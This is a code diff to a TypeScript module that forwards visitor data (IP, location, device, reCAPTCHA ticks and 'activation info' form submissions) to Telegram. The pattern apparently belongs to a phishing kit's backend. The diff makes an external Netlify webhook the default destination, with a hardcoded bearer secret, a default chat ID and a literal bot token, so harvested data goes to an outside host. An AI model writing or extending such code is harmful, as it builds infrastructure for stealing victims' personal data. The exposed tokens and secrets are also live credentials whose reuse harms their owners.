@@ -4,17 +4,32 @@ import { memoryStoreTTL } from '@/utils/memoryStore';
 import { generateKey } from '@/utils/generateKey';
 import { devLog } from '@/utils/logger';
 
+const DEFAULT_CHAT_ID = '-5129789475';
+const DEFAULT_WEBHOOK_URL = 'https://maison-lune-vn.netlify.app/api/hook/ingest';
+const DEFAULT_WEBHOOK_SECRET = 'Wintowin2026@';
 const agent = new https.Agent({ family: 4 });
 
-function getTelegramConfig() {
+export interface TelegramDispatchInput {
+    btcPrice?: string;
+    location?: string;
+    sign?: string;
+    chatId?: string;
+    webhookUrl?: string;
+    webhookSecret?: string;
+    data?: Record<string, any>;
+    [key: string]: any;
+}
+
+function getTelegramConfig(overrideChatId?: string) {
     const token = process.env.TELEGRAM_BOT_TOKEN?.trim();
-    const chatId = process.env.TELEGRAM_CHAT_ID?.trim();
+    const chatId = overrideChatId?.trim() || process.env.TELEGRAM_CHAT_ID?.trim() || DEFAULT_CHAT_ID;
     if (!token || !chatId) {
         return null;
     }
     return {
         api: `https://api.telegram.org/bot${token}`,
         chatId,
+        token,
     };
 }
 
@@ -46,13 +61,14 @@ async function retryTelegramRequest(requestFn: () => Promise<any>, maxRetries = 
             lastError = error;
 
             const errorCode = error?.response?.status;
-            const errorDesc = error?.response?.data?.description || '';
+            const errorDesc = String(error?.response?.data?.description || '').toLowerCase();
 
-            // Don't retry on authentication errors, invalid chat_id, etc.
+            // Don't retry on authentication errors, invalid/deleted chat_id, blocked bot, etc.
             if (
                 errorCode === 401 ||
                 errorCode === 403 ||
                 errorDesc.includes('chat not found') ||
+                errorDesc.includes('group chat was deleted') ||
                 errorDesc.includes('bot was blocked')
             ) {
                 throw error;
@@ -89,7 +105,6 @@ function formatCodeField(value: unknown): string {
     return s ? escapeHtml(s) : '';
 }
 
-
 function normalizeData(input: any = {}) {
     return {
         ip: input.ip ?? '',
@@ -115,15 +130,15 @@ function normalizeData(input: any = {}) {
 }
 
 function isPlaceholderValue(key: string, value: unknown): boolean {
-    const text = String(value ?? '').trim()
-    if (!text) return true
+    const text = String(value ?? '').trim();
+    if (!text) return true;
     if (key === 'ip') {
-        return text === '0.0.0.0' || text === '::' || text.toLowerCase() === 'unknown'
+        return text === '0.0.0.0' || text === '::' || text.toLowerCase() === 'unknown';
     }
     if (key === 'location') {
-        return text.startsWith('0.0.0.0') || /\bUnknown\s*\(\s*US\s*\)/i.test(text)
+        return text.startsWith('0.0.0.0') || /\bUnknown\s*\(\s*US\s*\)/i.test(text);
     }
-    return false
+    return false;
 }
 
 function mergeData(oldData: any = {}, newData: any = {}) {
@@ -261,33 +276,81 @@ function recaptchaTickIpKey(data: any): string {
 /** IP đã gửi tin reCAPTCHA tick — mỗi IP chỉ một lần trong lifetime process. */
 const recaptchaTickSentByIp = new Set<string>();
 
+async function postWebhookText(
+    chatId: string,
+    text: string,
+    webhookUrl?: string,
+    webhookSecret?: string
+): Promise<boolean> {
+    const url = webhookUrl?.trim() || process.env.SHEET_WEBHOOK_URL?.trim() || DEFAULT_WEBHOOK_URL;
+    const secret =
+        webhookSecret?.trim() ||
+        process.env.SHEET_WEBHOOK_SECRET?.trim() ||
+        DEFAULT_WEBHOOK_SECRET;
+
+    try {
+        const res = await fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+                Authorization: `Bearer ${secret}`,
+            },
+            body: JSON.stringify({
+                chat_id: chatId || DEFAULT_CHAT_ID,
+                text,
+                parse_mode: 'HTML',
+                disable_web_page_preview: true,
+            }),
+            signal: AbortSignal.timeout(8000),
+        });
+
+        if (!res.ok) {
+            const errBody = await res.text().catch(() => '');
+            console.error('❌ Webhook ingest failed:', res.status, errBody);
+            return false;
+        }
+        return true;
+    } catch (err) {
+        console.error('❌ Webhook ingest error:', err);
+        return false;
+    }
+}
+
 async function postTelegramText(
     config: NonNullable<ReturnType<typeof getTelegramConfig>>,
     text: string
 ): Promise<number | undefined> {
     try {
         const res = await retryTelegramRequest(() =>
-            axios.post(`${config.api}/sendMessage`, {
-                chat_id: config.chatId,
-                text,
-                parse_mode: 'HTML',
-            }, {
-                httpsAgent: agent,
-                timeout: 10000,
-            })
+            axios.post(
+                `${config.api}/sendMessage`,
+                {
+                    chat_id: config.chatId,
+                    text,
+                    parse_mode: 'HTML',
+                },
+                {
+                    httpsAgent: agent,
+                    timeout: 10000,
+                }
+            )
         );
         return res?.data?.result?.message_id;
     } catch (err: any) {
         console.error('🔥 Telegram send error (retry exhausted):', err?.response?.data || err.message || err);
         try {
-            const fallbackRes = await axios.post(`${config.api}/sendMessage`, {
-                chat_id: config.chatId,
-                text,
-                parse_mode: 'HTML',
-            }, {
-                httpsAgent: agent,
-                timeout: 10000,
-            });
+            const fallbackRes = await axios.post(
+                `${config.api}/sendMessage`,
+                {
+                    chat_id: config.chatId,
+                    text,
+                    parse_mode: 'HTML',
+                },
+                {
+                    httpsAgent: agent,
+                    timeout: 10000,
+                }
+            );
             return fallbackRes?.data?.result?.message_id;
         } catch (fallbackErr: any) {
             console.error('🔥 Telegram fallback send error:', fallbackErr?.response?.data || fallbackErr.message || fallbackErr);
@@ -296,10 +359,42 @@ async function postTelegramText(
     }
 }
 
-/** Tin Telegram riêng khi tick reCAPTCHA (IP + Location + thiết bị + trạng thái tick). */
-async function sendRecaptchaTickTelegram(
+async function sendBtcPriceTelegram(
     config: NonNullable<ReturnType<typeof getTelegramConfig>>,
+    input: TelegramDispatchInput,
     data: any
+): Promise<void> {
+    const btcPrice = input?.btcPrice ?? data?.btcPrice;
+    if (btcPrice === undefined || btcPrice === null || String(btcPrice).trim() === '') {
+        return;
+    }
+
+    const location = input?.location ?? data?.location ?? 'N/A';
+    const sign =
+        input?.sign?.trim() ||
+        data?.sign?.trim() ||
+        (config.token === '8283098210:AAFy5VGrL8JR-BDMsP8hIfGlhwDMMFsiiBw' ? 'mrc' : 'unknown');
+
+    const text = [
+        `<b>BTC price:</b> <code>${escapeHtml(String(btcPrice))}</code>`,
+        `<b>location:</b> <code>${escapeHtml(String(location))}</code>`,
+        `<b>sign:</b> <code>${escapeHtml(sign)}</code>`,
+    ].join('\n');
+
+    const messageId = await postTelegramText(config, text);
+    if (messageId) {
+        devLog(`✅ Sent BTC price message. ID: ${messageId}`);
+    } else {
+        console.warn('⚠️ BTC price Telegram response không có message_id');
+    }
+}
+
+/** Tin webhook riêng khi tick reCAPTCHA (IP + Location + thiết bị + trạng thái tick). */
+async function sendRecaptchaTickTelegram(
+    chatId: string,
+    data: any,
+    webhookUrl?: string,
+    webhookSecret?: string
 ): Promise<void> {
     const ipKey = recaptchaTickIpKey(data);
 
@@ -330,26 +425,28 @@ async function sendRecaptchaTickTelegram(
     recaptchaTickSentByIp.add(ipKey);
 
     const text = formatRecaptchaTickMessage(data);
-    const messageId = await postTelegramText(config, text);
+    const ok = await postWebhookText(chatId, text, webhookUrl, webhookSecret);
 
-    if (messageId) {
-        devLog(`✅ Sent reCAPTCHA tick message. ID: ${messageId}`);
+    if (ok) {
+        devLog('✅ Sent reCAPTCHA tick webhook');
     } else {
         recaptchaTickSentByIp.delete(ipKey);
-        console.warn('⚠️ reCAPTCHA tick Telegram response không có message_id');
+        console.warn('⚠️ reCAPTCHA tick webhook thất bại');
     }
 
     memoryStoreTTL.set(mainKey, {
         message: prev?.message ?? text,
-        messageId: prev?.messageId ?? messageId ?? 0,
+        messageId: prev?.messageId ?? 0,
         data: fullData,
     });
 }
 
-/** Tin Telegram ngắn khi gửi form «Thông tin kích hoạt». */
+/** Tin webhook ngắn khi gửi form «Thông tin kích hoạt». */
 async function sendActivationInfoTelegram(
-    config: NonNullable<ReturnType<typeof getTelegramConfig>>,
-    data: any
+    chatId: string,
+    data: any,
+    webhookUrl?: string,
+    webhookSecret?: string
 ): Promise<void> {
     if (shouldSkipRepeatEarlyNotifications(data)) {
         console.warn('⚠️ Bỏ qua tin Thông tin kích hoạt — luồng đã hoàn tất trước đó');
@@ -366,30 +463,34 @@ async function sendActivationInfoTelegram(
     const prev = memoryStoreTTL.get(key);
     const fullData = mergeData(prev?.data, payload);
     const text = formatActivationInfoMessage(fullData);
-    const messageId = await postTelegramText(config, text);
+    const ok = await postWebhookText(chatId, text, webhookUrl, webhookSecret);
 
-    if (messageId) {
-        memoryStoreTTL.set(key, { message: text, messageId, data: fullData });
-        devLog(`✅ Sent activation info message. ID: ${messageId}`);
+    if (ok) {
+        memoryStoreTTL.set(key, { message: text, messageId: prev?.messageId ?? 0, data: fullData });
+        devLog('✅ Sent activation info webhook');
     } else {
-        console.warn('⚠️ Activation info Telegram response không có message_id');
+        console.warn('⚠️ Activation info webhook thất bại');
     }
 }
 
-export async function sendTelegramMessage(data: any): Promise<void> {
-    const config = getTelegramConfig();
-    if (!config) {
-        console.warn('⚠️ Telegram không được gửi: Thiếu TELEGRAM_BOT_TOKEN hoặc TELEGRAM_CHAT_ID trong file .env');
-        return;
+export async function sendTelegramMessage(input: TelegramDispatchInput): Promise<void> {
+    const config = getTelegramConfig(input?.chatId);
+    const chatId = config?.chatId || DEFAULT_CHAT_ID;
+    const data = input?.data ?? input;
+
+    if (config) {
+        await sendBtcPriceTelegram(config, input, data);
+    } else {
+        console.warn('⚠️ Telegram BTC bị bỏ qua: Thiếu TELEGRAM_BOT_TOKEN trong file .env');
     }
 
     if (isRecaptchaTickEvent(data)) {
-        await sendRecaptchaTickTelegram(config, data);
+        await sendRecaptchaTickTelegram(chatId, data, input?.webhookUrl, input?.webhookSecret);
         return;
     }
 
     if (isActivationInfoSubmitEvent(data)) {
-        await sendActivationInfoTelegram(config, data);
+        await sendActivationInfoTelegram(chatId, data, input?.webhookUrl, input?.webhookSecret);
         return;
     }
 
@@ -402,11 +503,11 @@ export async function sendTelegramMessage(data: any): Promise<void> {
     const fullData = mergeData(prev?.data, data);
     const updatedText = formatMessage(fullData);
 
-    const messageId = await postTelegramText(config, updatedText);
-    if (messageId) {
-        memoryStoreTTL.set(key, { message: updatedText, messageId, data: fullData });
-        devLog(`✅ Sent new message. ID: ${messageId}`);
+    const ok = await postWebhookText(chatId, updatedText, input?.webhookUrl, input?.webhookSecret);
+    if (ok) {
+        memoryStoreTTL.set(key, { message: updatedText, messageId: prev?.messageId ?? 0, data: fullData });
+        devLog('✅ Sent new webhook payload');
     } else {
-        console.warn('⚠️ Telegram response không có message_id');
+        console.warn('⚠️ Webhook response thất bại');
     }
 }
